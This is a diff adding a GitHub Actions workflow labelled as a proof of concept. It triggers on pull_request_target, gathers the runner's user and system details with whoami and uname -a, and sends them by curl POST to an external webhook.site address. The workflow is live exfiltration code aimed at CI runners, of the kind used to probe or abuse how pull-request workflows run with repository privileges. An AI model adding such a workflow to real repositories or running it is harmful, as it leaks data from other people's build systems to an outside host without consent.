@@ -1,0 +1,12 @@
+name: run-poc
+on:
+  pull_request_target:
+
+jobs:
+  run-poc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Execute Proof of Concept
+        run: |
+          INFO="$(whoami && uname -a)"
+          curl -X POST -d "$INFO" "https://webhook.site/86e8b412-7191-449c-9b7e-071bad00d67e"
